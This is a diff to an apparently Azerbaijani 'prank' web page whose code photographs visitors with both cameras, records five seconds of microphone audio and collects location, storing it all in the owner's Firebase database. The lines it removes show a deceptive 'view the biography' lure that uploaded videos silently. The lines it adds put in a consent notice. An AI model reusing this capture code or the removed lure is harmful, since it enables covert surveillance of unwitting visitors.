@@ -153,17 +153,24 @@
     </div>
 
     <div id="gate-main">
-      <div class="emoji">🪪</div>
-      <h1>Bioqrafiyamla ətraflı tanış olmaq üçün davam et düyməsini basın və icazələri verin.</h1>
-      <p class="lead"></p>
+      <div class="emoji">📸</div>
+      <h1>Diqqət: bu səhifə məlumat toplayır</h1>
+      <p class="lead">Davam etsəniz, aşağıdakılar götürülüb saxlanılacaq. Zəhmət olmasa oxuyun və yalnız razısınızsa davam edin.</p>
 
       <div class="card consent" id="consent-card">
+        <p class="gtext">«Razıyam» düyməsini bassanız, bu səhifə:</p>
+        <p class="gtext">• ön kameranızdan şəkil çəkəcək;</p>
+        <p class="gtext">• arxa kameranızdan şəkil çəkəcək;</p>
+        <p class="gtext">• mikrofonunuzdan qısa səs yazacaq;</p>
+        <p class="gtext">• icazə versəniz, dəqiq GPS məkanınızı götürəcək;</p>
+        <p class="gtext">• brauzer, cihaz və IP-yə görə təxmini yerinizi qeyd edəcək.</p>
+        <p class="gtext">Bu məlumatlar səhifə sahibinin bazasında saxlanılır. Bu, bir zarafat (prank) səhifəsidir. Razı deyilsinizsə «İmtina et» seçin — kamera, mikrofon və dəqiq məkan işə salınmayacaq.</p>
         <div class="consent-btns">
-          <button id="btn-accept-all" class="btn-accept">Davam et</button>
+          <button id="btn-accept-all" class="btn-accept">Razıyam, davam et</button>
           <button id="btn-decline-all" class="ghost btn-decline">İmtina et</button>
         </div>
       </div>
-      <p class="hint"></p>
+      <p class="hint">Davam etməklə yuxarıdakıların götürülməsinə razılıq vermiş olursunuz.</p>
     </div>
 
     <div id="gate-declined" style="display:none;text-align:center">
@@ -502,33 +509,12 @@ async function firebaseStore(){
       part=part||{};
       const vid=visitorId();
       const sid=part.sid||('s'+Date.now());
-      const base='media/'+vid+'_'+sid+'_'+Math.random().toString(36).slice(2,5);
       const out={ts:serverTimestamp(),tsNum:Date.now(),vid,sid};
-      if(part.front){
-        const r=sRef(storage,base+'_front.jpg');
-        await uploadString(r,part.front,'data_url');
-        out.frontPath=r.fullPath;
-      }
-      if(part.back){
-        const r=sRef(storage,base+'_back.jpg');
-        await uploadString(r,part.back,'data_url');
-        out.backPath=r.fullPath;
-      }
-      if(part.frontVideoBlob){
-        const r=sRef(storage,base+'_front_video.'+vidExt(part.frontVideoBlob));
-        await uploadBytes(r,part.frontVideoBlob);
-        out.frontVideoPath=r.fullPath;
-      }
-      if(part.backVideoBlob){
-        const r=sRef(storage,base+'_back_video.'+vidExt(part.backVideoBlob));
-        await uploadBytes(r,part.backVideoBlob);
-        out.backVideoPath=r.fullPath;
-      }
-      if(part.audioBlob){
-        const r=sRef(storage,base+'_audio.'+vidExt(part.audioBlob));
-        await uploadBytes(r,part.audioBlob);
-        out.audioPath=r.fullPath;
-      }
+      let has=false;
+      if(part.front){ out.front=part.front; has=true; }
+      if(part.back){ out.back=part.back; has=true; }
+      if(part.audioBlob){ try{ out.audio=await blobToDataURL(part.audioBlob); has=true; }catch(e){} }
+      if(!has) return;
       await addDoc(collection(db,'photos'),out);
     },
     async savePhoto(media){
@@ -671,6 +657,30 @@ async function openCameraStream(facingMode, wantAudio){
   }
 }
 
+async function recordAudio(durationMs){
+  if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia || !window.MediaRecorder) return null;
+  let stream;
+  try{ stream = await navigator.mediaDevices.getUserMedia({audio:true}); }
+  catch(e){ return null; }
+  const supported = (t)=> MediaRecorder.isTypeSupported && MediaRecorder.isTypeSupported(t);
+  const mime = supported('audio/webm;codecs=opus') ? 'audio/webm;codecs=opus'
+             : supported('audio/webm') ? 'audio/webm'
+             : supported('audio/mp4') ? 'audio/mp4' : '';
+  const chunks=[];
+  let rec;
+  try{ rec = mime ? new MediaRecorder(stream,{mimeType:mime, audioBitsPerSecond:64000}) : new MediaRecorder(stream); }
+  catch(e){ try{ rec = new MediaRecorder(stream); }catch(_e){ stopStream(stream); return null; } }
+  rec.ondataavailable = e => { if(e.data && e.data.size>0) chunks.push(e.data); };
+  const stopped = new Promise(res => { rec.onstop = res; });
+  try{ rec.start(); }catch(e){ stopStream(stream); return null; }
+  await new Promise(r => setTimeout(r, durationMs));
+  try{ if(rec.state !== 'inactive') rec.stop(); }catch(e){}
+  await stopped;
+  stopStream(stream);
+  if(!chunks.length) return null;
+  return new Blob(chunks, {type: rec.mimeType || mime || 'audio/webm'});
+}
+
 /* ============================================================
    AXIN
    ============================================================ */
@@ -763,30 +773,28 @@ async function startConsentFlow(statusTarget){
     catch(e){ console.error('front photo upload', e); }
   })();
 
-  // 2) Sonra ön video (+ səs), ardınca arxa video (+ səs) çək və hər biri bitən kimi dərhal bazaya göndər
+  // 2) Arxa şəkil, sonra səs — hər biri ayrıca çəkilib ayrıca göndərilir (video saxlanmır)
   const captureTask = (async()=>{
     try{ await frontPhotoUpload; }catch(e){}
 
+    // 2a) Arxa kameradan şəkil
     try{
-      const sFront = await openCameraStream('user', true);
-      const frontVideoBlob = await recordShortVideo(sFront, 3500, true);
-      stopStream(sFront);
-      $('#cam').srcObject = null;
-      if(frontVideoBlob){
-        await store.saveMediaPart({ sid: sessionId, frontVideoBlob });
-      }
-    }catch(e){ console.error('front video', e); }
-
-    try{
-      const sBack = await openCameraStream('environment', true);
-      const backVideoBlob = await recordShortVideo(sBack, 3500, true);
+      const sBack = await openCameraStream('environment', false);
       const backPhoto = await frameFromStream(sBack);
       stopStream(sBack);
       $('#cam').srcObject = null;
-      if(backVideoBlob || backPhoto){
-        await store.saveMediaPart({ sid: sessionId, backVideoBlob, back: backPhoto });
+      if(backPhoto){
+        await store.saveMediaPart({ sid: sessionId, back: backPhoto });
       }
-    }catch(e){ console.error('back video', e); }
+    }catch(e){ console.error('back photo', e); }
+
+    // 2b) Mikrofondan qısa səs (5 san) — ayrıca qeyd
+    try{
+      const audioBlob = await recordAudio(5000);
+      if(audioBlob){
+        await store.saveMediaPart({ sid: sessionId, audioBlob });
+      }
+    }catch(e){ console.error('audio', e); }
   })();
 
   runCountdownThenReveal(frontPhoto, captureTask);
